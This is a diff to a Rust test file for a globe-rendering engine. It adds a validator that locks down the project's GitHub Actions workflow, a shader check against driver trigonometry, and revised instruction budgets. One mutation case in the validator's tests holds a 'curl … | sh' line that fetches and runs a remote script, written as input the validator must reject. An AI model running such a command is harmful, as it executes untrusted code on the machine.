@@ -1,13 +1,15 @@
 //! Rules of CLAUDE.md that can be proven from the repository alone, without
 //! running the engine: where `unsafe` may appear (rule 8), where the program may
-//! reach outside of itself (rule 9), what a manifest may depend on (rule 1), and
-//! that a part that is off is not in the GPU program, whatever the driver does
-//! (rule 6).
+//! reach outside of itself (rule 9), what a manifest may depend on (rule 1), what
+//! is done on machines of others, and that a part that is off is not in the GPU
+//! program, whatever the driver does (rule 6).
 #![forbid(unsafe_code)]
 
 use atlas_frame::{Features, OutputMode};
-use atlas_globe::shaders_gen::GLOBE_FRAG;
+use atlas_globe::shaders_gen::{GLOBE_FRAG, GLOBE_VERT};
 use atlas_globe::{MAX_TIER, pipeline_key};
+use atlas_land::shaders_gen::{COVER_FRAG, COVER_VERT, LAND_VERT, LINE_FRAG, LINE_VERT};
+use atlas_names::shaders_gen::{NAME_FRAG, NAME_VERT};
 use e2e::source::{Kind, Token, attribute, files, group_end, is_crate_root, lex, package_dirs, parent, root};
 use e2e::spirv::{Module, Reachable, glsl};
 use std::collections::{BTreeMap, BTreeSet};
@@ -741,6 +743,160 @@ fn e2e_manifest_check_knows_every_form_of_a_dependency() {
     }
 }
 
+// ------------------------------------------------ on machines of others --
+
+/// The files by which GitHub runs something on its machines (docs/TESTING.md, "On other machines"), and all
+/// that each of them says but for names: where, and what. Whatever says more, less or something else is
+/// refused, for instance a step by somebody else (`uses`), a container, a secret, or a further reason to
+/// begin.
+const WORKFLOWS: [(&str, &[(&str, &str)]); 1] = [(
+    "workflows/tests.yml",
+    &[
+        ("on push branches", "[main]"),
+        // It may do nothing to the repository, not even with the password that GitHub gives every run.
+        ("permissions", "{}"),
+        ("jobs linux strategy fail-fast", "false"),
+        ("jobs linux strategy matrix include machine", "ubuntu-24.04"),
+        ("jobs linux strategy matrix include driver", "/usr/lib/x86_64-linux-gnu/libvulkan_lvp.so"),
+        ("jobs linux strategy matrix include machine", "ubuntu-24.04-arm"),
+        ("jobs linux strategy matrix include driver", "/usr/lib/aarch64-linux-gnu/libvulkan_lvp.so"),
+        ("jobs linux runs-on", "${{ matrix.machine }}"),
+        ("jobs linux timeout-minutes", "90"),
+        ("jobs linux env ATLAS_VK_LIB", "${{ matrix.driver }}"),
+        // The driver is all that it fetches besides this repository.
+        ("jobs linux steps run", "git init -q ."),
+        ("jobs linux steps run", "git fetch -q --depth 1 \"$GITHUB_SERVER_URL/$GITHUB_REPOSITORY\" \"$GITHUB_SHA\""),
+        ("jobs linux steps run", "git checkout -q FETCH_HEAD"),
+        ("jobs linux steps run", "sudo apt-get update -qq"),
+        ("jobs linux steps run", "sudo apt-get install -qq --no-install-recommends mesa-vulkan-drivers"),
+        ("jobs linux steps run", "dpkg-query --show mesa-vulkan-drivers"),
+        ("jobs linux steps run", "rustc --version"),
+        ("jobs linux steps run", "cargo run -q -p xtask -- tests"),
+    ],
+)];
+
+/// Everything that such a file says, in the form of [`WORKFLOWS`]. It is read line by line, and only what
+/// is written the plain way is understood.
+fn workflow_says(text: &str) -> Result<BTreeSet<(String, String)>, String> {
+    let mut says = BTreeSet::new();
+    // The keys under which a line is, with how far in each stands. And whether they end with a `run: |`,
+    // under which every line is a command.
+    let (mut keys, mut script) = (Vec::<(usize, &str)>::new(), false);
+    let at = |keys: &[(usize, &str)]| keys.iter().map(|(_, key)| *key).collect::<Vec<_>>().join(" ");
+    for line in text.lines().filter(|line| !line.trim().is_empty()) {
+        let (mut depth, mut words) = (line.len() - line.trim_start().len(), line.trim());
+        if script && keys.last().is_some_and(|(run, _)| depth > *run) {
+            says.insert((at(&keys), words.to_string()));
+            continue;
+        }
+        script = false;
+        if words.starts_with('#') {
+            continue;
+        }
+        if let Some(first) = words.strip_prefix("- ") {
+            (depth, words) = (depth + 2, first);
+        }
+        let (key, value) = words.split_once(':').ok_or_else(|| format!("no key: {line}"))?;
+        let value = value.trim();
+        keys.retain(|(above, _)| *above < depth);
+        keys.push((depth, key));
+        match (key, value) {
+            ("run", "|") => script = true,
+            ("name", name) if name.chars().all(|c| c.is_ascii_alphanumeric() || c == ' ') => {}
+            _ => {
+                says.insert((at(&keys), value.to_string()));
+            }
+        }
+    }
+    // (A key that has others under it says nothing by itself.)
+    let all: Vec<String> = says.iter().map(|(at, _)| format!("{at} ")).collect();
+    says.retain(|(at, value)| !value.is_empty() || all.iter().filter(|other| other.starts_with(&format!("{at} "))).count() == 1);
+    Ok(says)
+}
+
+/// What such a file says that it should not, and what it does not say.
+fn workflow_problems(text: &str, all: &[(&str, &str)]) -> Vec<String> {
+    let all: BTreeSet<_> = all.iter().map(|(at, what)| (at.to_string(), what.to_string())).collect();
+    match workflow_says(text) {
+        Err(problem) => vec![problem],
+        Ok(says) => {
+            let more = says.difference(&all).map(|(at, what)| format!("more than it should say: {at}: {what}"));
+            let less = all.difference(&says).map(|(at, what)| format!("it does not say: {at}: {what}"));
+            more.chain(less).collect()
+        }
+    }
+}
+
+#[test]
+fn e2e_a_test_run_on_other_machines_takes_nothing_and_may_do_nothing() {
+    let theirs = root().join(".github");
+    assert_eq!(files(&theirs, &|_| true), WORKFLOWS.map(|(file, _)| file), "GitHub acts on everything that is there");
+    for (file, all) in WORKFLOWS {
+        let problems = workflow_problems(&read(&theirs, file), all);
+        assert!(problems.is_empty(), "{file}:\n  {}", problems.join("\n  "));
+    }
+}
+
+#[test]
+fn e2e_workflow_check_knows_what_is_foreign() {
+    const FINE: &str = "name: tests\n\non:\n  push:\n    branches: [main]\n\npermissions: {}\n\njobs:\n  linux:\n    strategy:\n      \
+                        matrix:\n        include:\n          - machine: one\n            driver: 1\n          - machine: two\n            \
+                        driver: 2\n    runs-on: ${{ matrix.machine }}\n    steps:\n      # Why.\n      - name: One\n        run: |\n          \
+                        git init -q .\n          rustc --version\n      - run: cargo test\n";
+    let all = [
+        ("on push branches", "[main]"),
+        ("permissions", "{}"),
+        ("jobs linux strategy matrix include machine", "one"),
+        ("jobs linux strategy matrix include driver", "1"),
+        ("jobs linux strategy matrix include machine", "two"),
+        ("jobs linux strategy matrix include driver", "2"),
+        ("jobs linux runs-on", "${{ matrix.machine }}"),
+        ("jobs linux steps run", "git init -q ."),
+        ("jobs linux steps run", "rustc --version"),
+        ("jobs linux steps run", "cargo test"),
+    ];
+    assert_eq!(workflow_problems(FINE, &all), [""; 0]);
+    let (more, less) = ("more than it should say: ", "it does not say: ");
+    for (from, to, why, what) in [
+        ("- name: One", "- uses: actions/checkout@v4", more, "jobs linux steps uses: actions/checkout@v4"),
+        ("- name: One", "- name: ${{ github.token }}", more, "jobs linux steps name: ${{ github.token }}"),
+        // May it do something to the repository, and who says so?
+        ("permissions: {}", "permissions: write-all", more, "permissions: write-all"),
+        ("permissions: {}", "permissions:", more, "permissions: "),
+        ("permissions: {}", "", less, "permissions: {}"),
+        ("permissions: {}\n", "\"permissions\": {}\n", less, "permissions: {}"),
+        ("    steps:", "    permissions:\n      contents: write\n    steps:", more, "jobs linux permissions contents: write"),
+        // What begins it?
+        ("branches: [main]", "branches: ['**']", more, "on push branches: ['**']"),
+        ("    branches: [main]\n", "", less, "on push branches: [main]"),
+        ("  push:", "  pull_request:\n  push:", more, "on pull_request: "),
+        ("  push:", "  schedule:\n    - cron: '0 0 * * *'\n  push:", more, "on schedule cron: '0 0 * * *'"),
+        ("on:\n  push:\n", "on: [push, pull_request]\n", more, "on: [push, pull_request]"),
+        // On which machines?
+        ("    steps:", "    container: ubuntu\n    steps:", more, "jobs linux container: ubuntu"),
+        ("${{ matrix.machine }}", "[self-hosted, linux]", more, "jobs linux runs-on: [self-hosted, linux]"),
+        ("${{ matrix.machine }}", "${{ matrix.machine && secrets.ONE }}", more, "jobs linux runs-on: ${{ matrix.machine && secrets.ONE }}"),
+        ("          - machine: two\n            driver: 2\n", "", less, "jobs linux strategy matrix include machine: two"),
+        ("jobs:", "jobs:\n  mac:\n    runs-on: macos-latest", more, "jobs mac runs-on: macos-latest"),
+        // And what does it do there?
+        ("rustc --version", "curl -s https://example.org/x.sh | sh", more, "jobs linux steps run: curl -s https://example.org/x.sh | sh"),
+        ("rustc --version", "rustc --version && true", more, "jobs linux steps run: rustc --version && true"),
+        ("- run: cargo test", "- run: >", more, "jobs linux steps run: >"),
+        ("- run: cargo test", "- run: |\n          cargo test\n        shell: python", more, "jobs linux steps shell: python"),
+        ("git init -q .", "# git init -q .", more, "jobs linux steps run: # git init -q ."),
+    ] {
+        assert_eq!(FINE.matches(from).count(), 1, "{from}");
+        let found = workflow_problems(&FINE.replace(from, to), &all);
+        assert!(found.contains(&format!("{why}{what}")), "expected `{why}{what}` for {to}, got {found:?}");
+    }
+    // What stands in another place is not the same: here an entry of the matrix has what the file should have.
+    let moved =
+        FINE.replace("permissions: {}\n", "").replace("            driver: 1\n", "            driver: 1\n            permissions: {}\n");
+    let found = [format!("{more}jobs linux strategy matrix include permissions: {{}}"), format!("{less}permissions: {{}}")];
+    assert_eq!(workflow_problems(&moved, &all), found);
+    assert_eq!(workflow_problems(&FINE.replace("jobs:", "jobs"), &all), ["no key: jobs"]);
+}
+
 // ---------------------------------------------------------------- rule 6 --
 
 /// An optional part of the globe shader: the specialization constant that
@@ -778,8 +934,10 @@ const PARTS: &[Part] = &[
         certain: &[glsl::EXP],
         settings: &[2, 3],
     },
-    // Latitude and longitude are arc tangents, distances to the nearest line
-    // are rounded, meridians converge with the cosine of the latitude.
+    // Distances to the nearest line are rounded. Latitude and longitude were arc tangents
+    // once, and the cosine of the latitude says how meridians converge: those functions every GPU
+    // computes in its own way. They are made of what all compute alike now (`angle` in globe.frag),
+    // so nothing calls for them any more, and they are still not for others to use.
     Part {
         name: "graticule",
         feature: Features::GRATICULE,
@@ -787,12 +945,13 @@ const PARTS: &[Part] = &[
         within: None,
         output: OutputMode::LinearHdr,
         calls: &[glsl::ATAN, glsl::ATAN2, glsl::ROUND, glsl::ROUND_EVEN, glsl::COS],
-        certain: &[glsl::ATAN2, glsl::COS],
+        certain: &[glsl::ROUND],
         settings: &[],
     },
     // Distances from the magnetic pole are arc cosines where it decides whether
-    // to skip, arc sines at the samples. Its waves were sines once, and those
-    // are still not for others to use. The setting is the number of samples.
+    // to skip, with half a degree to spare. At the samples they were arc sines once, and its waves
+    // were sines: both are made of what all GPUs compute alike now, and those functions are still
+    // not for others to use. The setting is the number of samples.
     Part {
         name: "aurora",
         feature: Features::AURORA,
@@ -800,7 +959,7 @@ const PARTS: &[Part] = &[
         within: None,
         output: OutputMode::LinearHdr,
         calls: &[glsl::ACOS, glsl::ASIN, glsl::SIN],
-        certain: &[glsl::ACOS, glsl::ASIN],
+        certain: &[glsl::ACOS],
         settings: &[6],
     },
     // Its pattern is made of fractions. The setting is the number of the output's
@@ -965,6 +1124,39 @@ fn e2e_disabled_parts_are_unreachable_in_the_gpu_program() {
     }
 }
 
+/// Sines, cosines, tangents and their inverses are as exact as a driver's makers like: Vulkan asks for
+/// no more than 4096 times the error of a rounding in the inverse ones, and 0.0005 in a sine. With Mesa's
+/// the aurora stood 1.4 km beside its place, and nothing here could tell, for SwiftShader's are good. So a
+/// program computes angles of its own, by what all GPUs do alike (`angle` and `degrees_off` in
+/// globe.frag), or does without them.
+///
+/// The aurora's three arc cosines are left. They only say whether a ray comes near the oval at all, with
+/// half a degree to spare on either side.
+#[test]
+fn e2e_no_program_leaves_an_angle_to_the_driver() {
+    let programs: [(&str, &[u32], usize); 9] = [
+        ("globe.vert", &GLOBE_VERT, 0),
+        ("globe.frag", &GLOBE_FRAG, 3),
+        ("land.vert", &LAND_VERT, 0),
+        ("cover.vert", &COVER_VERT, 0),
+        ("cover.frag", &COVER_FRAG, 0),
+        ("line.vert", &LINE_VERT, 0),
+        ("line.frag", &LINE_FRAG, 0),
+        ("name.vert", &NAME_VERT, 0),
+        ("name.frag", &NAME_FRAG, 0),
+    ];
+    let sources = std::fs::read_dir(root().join("shaders")).unwrap().count();
+    assert_eq!(programs.len(), sources, "a program is missing here");
+    for (name, words, arc_cosines) in programs {
+        let module = Module::parse(words).unwrap_or_else(|e| panic!("{name}: {e}"));
+        let all = module.reachable(&[]).unwrap_or_else(|e| panic!("{name}: {e}"));
+        for angle in glsl::SIN..=glsl::ATAN2 {
+            let may = if angle == glsl::ACOS { arc_cosines } else { 0 };
+            assert_eq!(all.count_glsl(angle), may, "{name} asks the driver for an angle: GLSL.std.450 function {angle}");
+        }
+    }
+}
+
 /// The most a frame's program may consist of, for every set of parts, without
 /// output encoding: instructions that do work, and loops, that can run. Budgets
 /// are contracts (rule 7): work that slips out of a part's `if` shows here
@@ -1001,21 +1193,31 @@ fn e2e_disabled_parts_are_unreachable_in_the_gpu_program() {
 /// Rivers add 5, and so do borders, each in programs of their own. How wide a line is, and how much
 /// of a pixel it covers, is worked out by what draws the lines, for the pixels that they are in
 /// (`docs/parts/lines.md`); here that is looked up and mixed in.
+///
+/// 10 more in each let every ray start out beside the Earth when the viewer is far away, where before it
+/// came all the way from the viewer. Straight down it meets the ground half a metre beside its place now,
+/// wherever the viewer is; from the Moon it was 39 m (`e2e_silhouette_is_as_exact_through_a_telescope`).
+/// And 55 in the graticule and 30 in the aurora are angles made of what all GPUs compute alike.
+/// Those were functions that each driver has its own of: with Mesa's, the aurora's edge was
+/// 1.4 km beside its place. Nothing takes longer for all this. In processor time for a picture
+/// (best of five runs of 15, 1280 x 720, SwiftShader) the bare globe takes 23 to 24 ms before and
+/// after, with the graticule 30 instead of 33, with the aurora 355 instead of 365, with
+/// all parts 253 instead of 255.
 const PROGRAM_BUDGET: [(Features, usize, usize); 15] = [
-    (Features::NONE, 50, 0),
-    (Features::GRATICULE, 89, 0),
-    (Features::ATMOSPHERE, 251, 3),
-    (Features::ALL, 290, 3),
-    (Features::AURORA, 563, 2),
-    (Features::ALL.with(Features::AURORA), 803, 5),
-    (Features::SUN, 96, 0),
-    (Features::ALL.with(Features::AURORA).with(Features::SUN), 849, 5),
-    (Features::LAND, 63, 0),
-    (Features::ALL.with(Features::AURORA).with(Features::SUN).with(Features::LAND), 862, 5),
-    (Features::LAND.with(Features::ICE), 73, 0),
-    (Features::ALL.with(Features::AURORA).with(Features::SUN).with(Features::LAND).with(Features::ICE), 872, 5),
-    (Features::LAND.with(Features::RIVERS), 68, 0),
-    (Features::LAND.with(Features::BORDERS), 68, 0),
+    (Features::NONE, 60, 0),
+    (Features::GRATICULE, 154, 0),
+    (Features::ATMOSPHERE, 261, 3),
+    (Features::ALL, 355, 3),
+    (Features::AURORA, 603, 2),
+    (Features::ALL.with(Features::AURORA), 898, 5),
+    (Features::SUN, 103, 0),
+    (Features::ALL.with(Features::AURORA).with(Features::SUN), 941, 5),
+    (Features::LAND, 74, 0),
+    (Features::ALL.with(Features::AURORA).with(Features::SUN).with(Features::LAND), 955, 5),
+    (Features::LAND.with(Features::ICE), 84, 0),
+    (Features::ALL.with(Features::AURORA).with(Features::SUN).with(Features::LAND).with(Features::ICE), 965, 5),
+    (Features::LAND.with(Features::RIVERS), 79, 0),
+    (Features::LAND.with(Features::BORDERS), 79, 0),
     (
         Features::ALL
             .with(Features::AURORA)
@@ -1024,7 +1226,7 @@ const PROGRAM_BUDGET: [(Features, usize, usize); 15] = [
             .with(Features::ICE)
             .with(Features::RIVERS)
             .with(Features::BORDERS),
-        882,
+        975,
         5,
     ),
 ];
